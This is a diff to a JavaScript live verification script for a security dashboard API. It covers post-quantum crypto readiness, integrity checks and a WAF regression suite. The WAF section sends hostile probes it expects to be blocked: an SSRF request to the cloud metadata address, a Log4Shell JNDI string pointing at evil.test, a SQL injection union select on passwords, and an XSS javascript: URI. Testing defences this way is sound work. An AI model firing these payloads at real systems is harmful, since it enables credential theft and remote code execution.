@@ -68,6 +68,10 @@ async function runVerificationSuite(targetUrl) {
     'no-store, max-age=0',
     'API routes must enforce Cache-Control: no-store'
   );
+  assert.ok(
+    healthRes.headers.get('ratelimit-limit'),
+    'API responses must include standard RateLimit-Limit header'
+  );
 
   const health = await healthRes.json();
   assert.equal(health.status, 'nominal', 'Server health status must be nominal');
@@ -77,19 +81,29 @@ async function runVerificationSuite(targetUrl) {
     `[verify-live] PASS /api/health (OpenSSL ${health.opensslVersion}, chainHead=${health.telemetryChainHead})`
   );
 
-  // 3. Live overview metrics + Bifrost + Crypto self-tests
+  // 3. Live overview metrics + 100% PQC + Bifrost + NIST FIPS 203/204/205 self-tests
   const ovRes = await fetch(`${targetUrl}/api/metrics/overview`, { cache: 'no-store' });
   assert.equal(ovRes.status, 200, '/api/metrics/overview must return HTTP 200');
   const overview = await ovRes.json();
   assert.equal(overview.fim.status, 'VERIFIED', 'Overview FIM must be VERIFIED');
   assert.equal(overview.bifrost.status, 'SEALED', 'Bifrost canary must initially be SEALED');
   assert.ok(overview.bifrost.shannonEntropy > 7.5, 'Bifrost canary Shannon entropy must exceed 7.5 bits/B');
+  assert.equal(overview.cryptoAudit.pqcReadinessScore, 100, 'PQC SBOM readiness score must be 100%');
+  assert.equal(
+    overview.cryptoAudit.compliantComponents,
+    overview.cryptoAudit.totalComponents,
+    'All SBOM components must be quantum-safe compliant'
+  );
   for (const [testName, passed] of Object.entries(overview.cryptoAudit.selfTests)) {
     assert.equal(passed, true, `Crypto self-test ${testName} must pass`);
   }
-  assert.ok(Array.isArray(overview.sbomInventory) && overview.sbomInventory.length >= 4, 'SBOM inventory missing');
+  assert.ok(
+    Array.isArray(overview.cryptoAudit.pqcBenchmarks) && overview.cryptoAudit.pqcBenchmarks.length >= 5,
+    'PQC benchmarks for FIPS 203/204/205 must be present'
+  );
+  assert.ok(Array.isArray(overview.sbomInventory) && overview.sbomInventory.length >= 6, 'SBOM inventory missing');
   console.log(
-    `[verify-live] PASS /api/metrics/overview (FIM=${overview.fim.verifiedCount}/${overview.fim.totalFiles}, Entropy=${overview.bifrost.shannonEntropy})`
+    `[verify-live] PASS /api/metrics/overview (PQC=${overview.cryptoAudit.pqcReadinessScore}%, FIM=${overview.fim.verifiedCount}/${overview.fim.totalFiles}, Entropy=${overview.bifrost.shannonEntropy})`
   );
 
   // 4. FIM verification check
@@ -123,12 +137,20 @@ async function runVerificationSuite(targetUrl) {
     `[verify-live] PASS POST /api/fim/bifrost/tamper-test (healed in ${tamperData.bifrost.healLatencyMs}ms)`
   );
 
-  // 7. Live crypto self-audit check
+  // 7. Live Full PQC Crypto Self-Audit + Hardening Posture Check
   const cryptoRes = await fetch(`${targetUrl}/api/crypto/audit`, { method: 'POST' });
   assert.equal(cryptoRes.status, 200, 'POST /api/crypto/audit must return HTTP 200');
   const cryptoData = await cryptoRes.json();
-  assert.ok(Object.values(cryptoData.selfTests).every(Boolean), 'All live crypto self-tests must pass');
-  console.log(`[verify-live] PASS POST /api/crypto/audit (${cryptoData.durationMs}ms)`);
+  assert.equal(cryptoData.pqcReadinessScore, 100, 'Full crypto audit must report 100% PQC score');
+  assert.ok(Object.values(cryptoData.selfTests).every(Boolean), 'All live PQC & AEAD self-tests must pass');
+  console.log(`[verify-live] PASS POST /api/crypto/audit (${cryptoData.durationMs}ms, PQC=${cryptoData.pqcReadinessScore}%)`);
+
+  const postureRes = await fetch(`${targetUrl}/api/security/hardening-posture`, { cache: 'no-store' });
+  assert.equal(postureRes.status, 200, 'GET /api/security/hardening-posture must return HTTP 200');
+  const posture = await postureRes.json();
+  assert.equal(posture.cnsa2Compliant, true, 'CNSA 2.0 compliance must be true');
+  assert.equal(posture.pqcSignatureValid, true, 'ML-DSA-65 chain-head attestation must verify');
+  console.log(`[verify-live] PASS /api/security/hardening-posture (CNSA2=${posture.cnsa2Compliant}, WAF=${posture.wafRulesArmed.length} rules)`);
 
   // 8. WAF & Input Sanitization Adversarial Regression Suite
   const wafOperatorRes = await fetch(`${targetUrl}/api/telemetry/drill`, {
@@ -147,6 +169,22 @@ async function runVerificationSuite(targetUrl) {
   const wafXssUriRes = await fetch(`${targetUrl}/api/health?next=javascript:alert(1)`);
   assert.equal(wafXssUriRes.status, 400, 'WAF must block javascript: URI scheme probes');
 
+  const wafSsrfRes = await fetch(`${targetUrl}/api/health?target=http://169.254.169.254/latest/meta-data/`);
+  assert.equal(wafSsrfRes.status, 400, 'WAF must block cloud metadata SSRF probes');
+
+  const wafJndiRes = await fetch(`${targetUrl}/api/health?q=${encodeURIComponent('${jndi:ldap://evil.test/x}')}`);
+  assert.equal(wafJndiRes.status, 400, 'WAF must block Log4Shell JNDI probes');
+
+  const wafSqliRes = await fetch(`${targetUrl}/api/health?q=${encodeURIComponent('1 union select password from users')}`);
+  assert.equal(wafSqliRes.status, 400, 'WAF must block SQLi union probes');
+
+  const wafWrongCtRes = await fetch(`${targetUrl}/api/telemetry/drill`, {
+    method: 'POST',
+    headers: { 'Content-Type': 'text/plain' },
+    body: 'drillType=pqc-sidechannel',
+  });
+  assert.equal(wafWrongCtRes.status, 415, 'Non-JSON POST payloads must be rejected with HTTP 415');
+
   const wafMalformedRes = await fetch(`${targetUrl}/api/telemetry/drill`, {
     method: 'POST',
     headers: { 'Content-Type': 'application/json' },
@@ -161,9 +199,9 @@ async function runVerificationSuite(targetUrl) {
     body: oversizedBody,
   });
   assert.equal(wafOversizeRes.status, 413, 'Payloads exceeding 64KB must return HTTP 413');
-  console.log('[verify-live] PASS WAF suite (operator injection, double-encoded traversal, null-byte, XSS URI, malformed JSON, 64KB cap)');
+  console.log('[verify-live] PASS WAF suite (operator, traversal, null-byte, XSS, SSRF IMDS, JNDI, SQLi, 415 CT guard, malformed JSON, 64KB cap)');
 
-  // 9. Allowlisted telemetry drill + full hash-chain verification
+  // 9. Allowlisted telemetry drill + Dual Hash & ML-DSA-65 chain verification
   const drillRes = await fetch(`${targetUrl}/api/telemetry/drill`, {
     method: 'POST',
     headers: { 'Content-Type': 'application/json' },
@@ -174,10 +212,12 @@ async function runVerificationSuite(targetUrl) {
   const chainRes = await fetch(`${targetUrl}/api/telemetry/verify-chain`, { cache: 'no-store' });
   assert.equal(chainRes.status, 200, '/api/telemetry/verify-chain must return HTTP 200');
   const chainData = await chainRes.json();
-  assert.equal(chainData.valid, true, 'Telemetry SHA-256 + HMAC chain must verify cleanly');
+  assert.equal(chainData.valid, true, 'Telemetry SHA-256/SHA3 + HMAC + ML-DSA-65 chain must verify cleanly');
+  assert.equal(chainData.pqcSignatureValid, true, 'ML-DSA-65 chain-head signature must verify cleanly');
+  assert.equal(chainData.pqcAlgorithm, 'FIPS-204 ML-DSA-65');
   assert.ok(chainData.verifiedCount >= 11, 'Verified telemetry count must reflect expanded baseline + runtime events');
   console.log(
-    `[verify-live] PASS /api/telemetry/verify-chain (${chainData.verifiedCount} sealed records)`
+    `[verify-live] PASS /api/telemetry/verify-chain (${chainData.verifiedCount} sealed records, ${chainData.pqcAlgorithm})`
   );
 }
 
